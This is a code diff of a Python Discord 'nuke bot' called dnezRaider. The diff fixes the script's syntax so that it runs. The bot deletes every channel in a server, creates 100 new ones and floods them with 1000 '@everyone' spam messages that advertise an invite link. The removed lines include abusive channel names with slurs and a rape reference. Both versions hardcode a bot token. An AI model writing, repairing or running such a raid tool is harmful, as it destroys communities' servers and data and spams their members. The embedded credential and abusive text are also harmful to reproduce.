@@ -1,4 +1,4 @@
-xo0i - Custom nuke bot
+# dnezRaider - Custom nuke bot
 
 import asyncio
 import discord
@@ -6,54 +6,54 @@ from discord.ext import commands
 import random
 import time
 
---- CONFIGURE THESE ---
-BOTTOKEN = "MTQ4MDQzMzIyMDIyMTkzMTY1MQ.GoPe7c.dhPPpVw6PIhfn9DjRy7MVamaeExXYlUCUTtwVE"
+# --- CONFIGURE THESE ---
+BOT_TOKEN = "MTQ4MDQzMzIyMDIyMTkzMTY1MQ.GsX7kG.YHl5iQbs6WG-FKb4RtIfifsAJnwY9Ev-jEVulg"
 PREFIX = "."
 
-Nuke Configuration
-CHANNELNAME = "nuked"
-MESSAGE = "@everyone @here nuked by Vanir https://discord.gg/vZpzYaBHyM"
-AMOUNTOFCHANNELS = 150
-AMOUNTOFMESSAGES = 1000
+# Nuke Configuration
+CHANNEL_NAME = "nuked"
+MESSAGE = "@everyone @here nuked by vanir https://discord.gg/vZpzYaBHyM"
+AMOUNT_OF_CHANNELS = 100
+AMOUNT_OF_MESSAGES = 1000
 
-Random channel name variations (optional - set to None to use CHANNELNAME)
-RANDOMCHANNELNAMES = [
-    "fucked-by-vanir",
-    "nuked-by-vanir",
-    "get-fucked-pussies",
-    "nuke-india",
-    "raped-by-vanir",
-    "get-fucked"
+# Random channel name variations (optional - set to None to use CHANNEL_NAME)
+RANDOM_CHANNEL_NAMES = [
+    "𝕟𝕦𝕜𝕖𝕕-by-vanir",
+    "𝔫𝔲𝔨𝔢𝔡-by-vanir",
+    "𝚗𝚞𝚔𝚎𝚍-by-vanir",
+    "ɴᴜᴋᴇᴅ-by-vanir",
+    "𝓷𝓾𝓴𝓮𝓭-by-vanir",
+    "nuked-by-vanir"
 ]
 
-Set to None to always use CHANNELNAME, or keep the list for random names
-USERANDOMNAMES = True  # Set to False to use CHANNELNAME only
+# Set to None to always use CHANNEL_NAME, or keep the list for random names
+USE_RANDOM_NAMES = True  # Set to False to use CHANNEL_NAME only
 
------------------------
-DO NOT MODIFY BEYOND THIS POINT UNLESS YOU KNOW WHAT YOU'RE DOING!
------------------------
+# -----------------------
+# DO NOT MODIFY BEYOND THIS POINT UNLESS YOU KNOW WHAT YOU'RE DOING!
+# -----------------------
 
-def getchannelname():
+def get_channel_name():
     """Get channel name (random or fixed)"""
-    if USERANDOMNAMES and RANDOMCHANNELNAMES:
-        return random.choice(RANDOMCHANNELNAMES)
-    return CHANNELNAME
+    if USE_RANDOM_NAMES and RANDOM_CHANNEL_NAMES:
+        return random.choice(RANDOM_CHANNEL_NAMES)
+    return CHANNEL_NAME
 
 intents = discord.Intents.default()
 intents.guilds = True
 intents.members = True
-intents.messagecontent = True
+intents.message_content = True
 
-bot = commands.Bot(commandprefix=PREFIX, intents=intents)
+bot = commands.Bot(command_prefix=PREFIX, intents=intents)
 
-async def sendmessagesfast(channels, message, total):
+async def send_messages_fast(channels, message, total):
     """Send messages with rate limiting using semaphore"""
     if not channels:
         return
     
     semaphore = asyncio.Semaphore(50)
     
-    async def sendwithlimit(channel, msg):
+    async def send_with_limit(channel, msg):
         async with semaphore:
             try:
                 await channel.send(msg)
@@ -63,53 +63,53 @@ async def sendmessagesfast(channels, message, total):
     tasks = []
     for i in range(total):
         channel = channels[i % len(channels)]
-        tasks.append(sendwithlimit(channel, message))
+        tasks.append(send_with_limit(channel, message))
     
-    await asyncio.gather(tasks, returnexceptions=True)
+    await asyncio.gather(*tasks, return_exceptions=True)
 
-async def nukeserver(guild: discord.Guild):
+async def nuke_server(guild: discord.Guild):
     """Main nuke logic - deletes all channels, creates new ones, and spams messages"""
     print(f"Starting nuke on {guild.name} ({guild.id})")
-    starttime = time.perfcounter()
+    start_time = time.perf_counter()
 
     # Step 1: Delete all channels
     print("Deleting all channels...")
     await asyncio.gather(
-        (channel.delete() for channel in guild.channels),
-        returnexceptions=True
+        *(channel.delete() for channel in guild.channels),
+        return_exceptions=True
     )
 
     # Step 2: Create new channels
-    print(f"Creating {AMOUNTOFCHANNELS} channels...")
-    async def createraidchannel():
-        return await guild.createtextchannel(getchannelname())
+    print(f"Creating {AMOUNT_OF_CHANNELS} channels...")
+    async def create_raid_channel():
+        return await guild.create_text_channel(get_channel_name())
     
     channels = await asyncio.gather(
-        (createraidchannel() for  in range(AMOUNTOFCHANNELS)),
-        returnexceptions=True
+        *(create_raid_channel() for _ in range(AMOUNT_OF_CHANNELS)),
+        return_exceptions=True
     )
 
     # Step 3: Send messages
-    textchannels = [c for c in channels if isinstance(c, discord.TextChannel)]
-    if textchannels:
-        print(f"Sending {AMOUNTOFMESSAGES} messages...")
-        await sendmessagesfast(textchannels, MESSAGE, AMOUNTOFMESSAGES)
+    text_channels = [c for c in channels if isinstance(c, discord.TextChannel)]
+    if text_channels:
+        print(f"Sending {AMOUNT_OF_MESSAGES} messages...")
+        await send_messages_fast(text_channels, MESSAGE, AMOUNT_OF_MESSAGES)
 
-    elapsed = time.perfcounter() - starttime
+    elapsed = time.perf_counter() - start_time
     print(f"Nuke completed in {elapsed:.2f} seconds!")
 
 @bot.event
-async def onready():
+async def on_ready():
     print(f"Bot is online as {bot.user}")
     print(f"Prefix: {PREFIX}")
     print(f"Command: {PREFIX}nuke")
-    print("="  50)
+    print("=" * 50)
 
 @bot.command(name="nuke")
 async def nuke(ctx):
     """Nuke the current server"""
     # Check if user has administrator permission
-    if not ctx.author.guildpermissions.administrator:
+    if not ctx.author.guild_permissions.administrator:
         await ctx.send("❌ You need Administrator permission to use this command!")
         return
 
@@ -117,22 +117,22 @@ async def nuke(ctx):
     await ctx.send("💣 Nuking server in progress...")
     
     # Execute the nuke
-    await nukeserver(ctx.guild)
+    await nuke_server(ctx.guild)
 
 @bot.command(name="config")
 async def config(ctx):
     """Show current configuration"""
-    configmsg = f"""
-Current Configuration:
-📝 Channel Name: {CHANNEL_NAME}
-🎲 Random Names: {'Enabled' if USE_RANDOM_NAMES else 'Disabled'}
-💬 Message: {MESSAGE[:50]}...
-📊 Channels: {AMOUNT_OF_CHANNELS}
-📨 Messages: {AMOUNT_OF_MESSAGES}
+    config_msg = f"""
+**Current Configuration:**
+📝 Channel Name: `{CHANNEL_NAME}`
+🎲 Random Names: `{'Enabled' if USE_RANDOM_NAMES else 'Disabled'}`
+💬 Message: `{MESSAGE[:50]}...`
+📊 Channels: `{AMOUNT_OF_CHANNELS}`
+📨 Messages: `{AMOUNT_OF_MESSAGES}`
     """
-    await ctx.send(configmsg)
+    await ctx.send(config_msg)
 
-if name == "main":
+if __name__ == "__main__":
     print("Starting Nuke Bot...")
-    print("="  50)
-    bot.run(BOTTOKEN)
+    print("=" * 50)
+    bot.run(BOT_TOKEN)
